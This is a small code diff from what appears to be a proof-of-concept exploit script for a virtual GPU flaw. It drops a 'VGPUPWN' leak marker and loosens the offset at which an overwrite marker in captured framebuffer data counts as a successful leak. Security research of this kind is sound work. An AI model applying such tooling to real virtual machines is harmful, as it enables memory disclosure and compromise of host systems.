@@ -5,7 +5,6 @@ import struct
 import sys
 import time
 
-MARKER_LEAK = b"VGPUPWN!VGPU"
 MARKER_OVERWRITE = b"ZRWZRWZRW"
 SCAN_STEP = 16384
 
@@ -224,7 +223,7 @@ def run_client(share, evidence, port, host, stop_event, max_seconds=80.0, wait_f
                         rect_stats["raw_bytes"] += len(rect[5])
                 window = reconstruct_window(rects)
                 pos = window.find(MARKER_OVERWRITE)
-                if pos >= 4096:
+                if pos >= 512:
                     result["leak_found"] = True
                     result["overwrite_found"] = True
                     result["leak_offset"] = pos
